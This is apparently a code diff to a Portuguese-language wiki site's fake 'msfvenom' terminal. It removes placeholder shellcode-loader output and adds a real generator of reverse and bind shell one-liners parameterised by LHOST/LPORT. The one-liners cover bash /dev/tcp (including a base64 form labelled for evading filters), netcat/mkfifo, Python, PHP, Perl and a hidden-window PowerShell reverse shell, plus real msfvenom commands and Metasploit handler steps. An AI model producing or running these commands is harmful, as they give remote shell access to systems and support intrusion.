@@ -1,7 +1,7 @@
 <!DOCTYPE html>
 <html lang="pt-BR">
 <head>
-<script data-almayer-shim>window.__SNAPSHOT_VERSION__='257f316';
+<script data-almayer-shim>window.__SNAPSHOT_VERSION__='e213e9c';
 /* ──────────────────────────────────────────────────────────────────────────
  * app-shim — injetado no TOPO do snapshot (app/index.html) pelo sync.
  * Roda ANTES de qualquer código do site. Objetivo: deixar o AlmayerWiki rodar
@@ -8390,45 +8390,52 @@ function runMsfvenom() {
     print(row('t-ok','── end payload ── */'));
     print('');
     print(row('t-warn','[!] Functional within this site only. Run it in DevTools (F12 → Console).'));
-  } else if (fmt === 'python') {
-    var b64=btoa('ALMAYER_PAYLOAD_'+payload+'_'+lhost+'_'+lport+'_'+Math.random().toString(36).slice(2,12));
-    print(row('t-ok','import base64, ctypes'));
-    print(row('t-ok','# Almayer MSF payload: '+payload+' encoder: '+enc+' iters: '+iters));
-    print(row('t-ok','shellcode = base64.b64decode("'+b64+'")'));
-    print(row('t-ok','ptr = ctypes.windll.kernel32.VirtualAlloc(0, len(shellcode), 0x3000, 0x40)'));
-    print(row('t-ok','ctypes.windll.kernel32.RtlMoveMemory(ptr, shellcode, len(shellcode))'));
-    print(row('t-ok','handle = ctypes.windll.kernel32.CreateThread(0, 0, ptr, 0, 0, 0)'));
-    print(row('t-ok','ctypes.windll.kernel32.WaitForSingleObject(handle, -1)'));
-  } else if (fmt === 'powershell') {
-    var b64=btoa('ALMAYER_PS_PAYLOAD_'+payload+'_'+lhost+'_'+lport+'_'+Math.random().toString(36).slice(2,12));
-    print(row('t-ok','# Almayer MSF PowerShell payload — '+payload));
-    print(row('t-ok','$s = [System.Convert]::FromBase64String("'+b64+'")'));
-    print(row('t-ok','$m = [System.Runtime.InteropServices.Marshal]::AllocHGlobal($s.Length)'));
-    print(row('t-ok','[System.Runtime.InteropServices.Marshal]::Copy($s, 0, $m, $s.Length)'));
-    print(row('t-ok','$t = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($m,[System.Func[int32]])'));
-    print(row('t-ok','$t.Invoke()'));
-  } else if (fmt === 'ruby') {
-    var b64=btoa('ALMAYER_RB_'+payload+'_'+lhost+'_'+lport+'_'+Math.random().toString(36).slice(2,10));
-    print(row('t-ok','# Almayer MSF Ruby stager — '+payload));
-    print(row('t-ok','require "base64"'));
-    print(row('t-ok','buf = Base64.decode64("'+b64+'")'));
-    print(row('t-ok','t = Thread.new { exec_shellcode(buf) }'));
-    print(row('t-ok','t.join'));
-  } else if (fmt === 'base64') {
-    var b64=btoa('ALMAYER_PAYLOAD_'+payload.toUpperCase()+'_LHOST='+lhost+'_LPORT='+lport+'_ENC='+enc+'_ITERS='+iters+'_'+Math.random().toString(36).slice(2,20));
-    print(row('t-ok',b64));
+    return;
+  }
+  if (payload.indexOf('almayer') === 0) {
+    print(row('t-warn','[!] Payload de ficção desta wiki. Selecione o formato "js_be" para a versão funcional no site.'));
+    return;
+  }
+  var isCmd = payload.indexOf('cmd/') === 0 || /reverse_(bash|powershell)|shell_bind/.test(payload);
+  if (isCmd) {
+    // GERADOR REAL: one-liners de reverse/bind shell parametrizados por LHOST/LPORT.
+    var bashline = 'bash -i >& /dev/tcp/'+lhost+'/'+lport+' 0>&1';
+    var b64bash = btoa(bashline);
+    var items = [
+      '# Bash:', bashline,
+      '# Bash (base64, driblar filtros):', 'bash -c "{echo,'+b64bash+'}|{base64,-d}|bash"',
+      '# sh + mkfifo + nc (sem -e):', 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc '+lhost+' '+lport+' >/tmp/f',
+      '# netcat (-e):', 'nc -e /bin/sh '+lhost+' '+lport,
+      '# Python3 (PTY):', "python3 -c 'import socket,os,pty;s=socket.socket();s.connect((\""+lhost+"\","+lport+"));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn(\"/bin/sh\")'",
+      '# PHP:', 'php -r \'$s=fsockopen("'+lhost+'",'+lport+');exec("/bin/sh -i <&3 >&3 2>&3");\'',
+      '# Perl:', 'perl -e \'use Socket;$i="'+lhost+'";$p='+lport+';socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};\'',
+      '# PowerShell:', "powershell -nop -W hidden -c \"$client = New-Object System.Net.Sockets.TCPClient('"+lhost+"',"+lport+");$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()\"",
+      '# Listener (na sua máquina):', 'nc -lvnp '+lport,
+      /bind/.test(payload) ? '# Bind shell (no alvo): nc -lvnp '+lport+' -e /bin/sh' : '# (reverse shell: inicie o listener acima antes de disparar)'
+    ];
+    _emitPayloads(out, 'msfvenom → reverse/bind shells reais  (LHOST='+lhost+' LPORT='+lport+')',
+      'One-liners prontos para uso autorizado. Escolha pela linguagem disponível no alvo.', items, 'revshells_'+lport+'.txt');
+    return;
+  }
+  // Payload de shellcode nativo: o navegador não monta shellcode. Emite o comando msfvenom real + handler.
+  var extMap = {exe:'exe',elf:'elf',raw:'bin',base64:'b64',python:'py',powershell:'ps1',ruby:'rb'};
+  var ext = extMap[fmt] || 'bin';
+  var cmd = 'msfvenom -p '+payload+' LHOST='+lhost+' LPORT='+lport +
+            (enc!=='none'&&enc!=='generic/none' ? ' -e '+enc+' -i '+iters : '') +
+            ' -f '+fmt+' -o payload.'+ext;
+  out.innerHTML = '';   // descarta o preâmbulo ilustrativo de tamanho; aqui a saída é o comando real
+  print(row('t-warn','[!] Shellcode nativo não é montado no navegador. Rode este comando no seu Kali autorizado:'));
+  print(row('t-ok', cmd));
+  print('');
+  print(row('t-dim','Handler para receber a conexão (msfconsole):'));
+  print(row('t-ok','use exploit/multi/handler'));
+  print(row('t-ok','set PAYLOAD '+payload));
+  print(row('t-ok','set LHOST '+lhost));
+  print(row('t-ok','set LPORT '+lport));
+  print(row('t-ok','run'));
+  if (typeof KaliBridge !== 'undefined' && KaliBridge.connected()) {
     print('');
-    print(row('t-dim','Decode with: echo "<above>" | base64 -d > payload.bin'));
-  } else {
-    /* raw/exe/elf — hex dump */
-    var hex = '';
-    for(var i=0;i<256;i++){if(i%16===0)hex+=(i===0?'':'\n')+('000'+i.toString(16)).slice(-4)+'  ';hex+=('0'+(Math.floor(Math.random()*256)).toString(16)).slice(-2)+' ';}
-    print(row('t-dim','Hex dump (first 256 bytes of '+finalSize+'b payload):'));
-    print(row('t-dim',hex));
-    if(enc!=='none'&&enc!=='generic/none'){
-      print('');
-      print(row('t-warn','[+] Encoder '+enc+' applied — signature entropy increased'));
-    }
+    print(row('t-dim','[KALI REAL] conectado — você pode iniciar o handler acima pelo MSF Console.'));
   }
 }
 
